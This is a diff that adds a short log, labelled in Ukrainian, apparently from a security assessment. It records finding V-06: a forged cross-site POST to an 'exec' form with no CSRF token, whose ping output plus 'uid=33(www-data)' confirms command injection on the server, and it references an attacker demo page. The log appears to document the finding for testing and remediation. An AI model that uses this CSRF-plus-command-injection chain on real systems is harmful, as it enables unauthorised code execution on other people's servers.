@@ -1,0 +1,14 @@
+[V-06] POST exec БЕЗ user_token, з підробленим Origin стороннього сайта
+		PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.
+64 bytes from 127.0.0.1: icmp_seq=1 ttl=64 time=0.068 ms
+64 bytes from 127.0.0.1: icmp_seq=2 ttl=64 time=0.043 ms
+64 bytes from 127.0.0.1: icmp_seq=3 ttl=64 time=0.034 ms
+64 bytes from 127.0.0.1: icmp_seq=4 ttl=64 time=0.052 ms
+
+--- 127.0.0.1 ping statistics ---
+4 packets transmitted, 4 received, 0% packet loss, time 3112ms
+rtt min/avg/max/mdev = 0.034/0.049/0.068/0.012 ms
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+
+[V-06] ПІДТВЕРДЖЕНО: форма exec не захищена анти-CSRF токеном → CSRF+CMDi
+[V-06] Демо-сторінка атакувальника: evidence/V-06/attacker.html
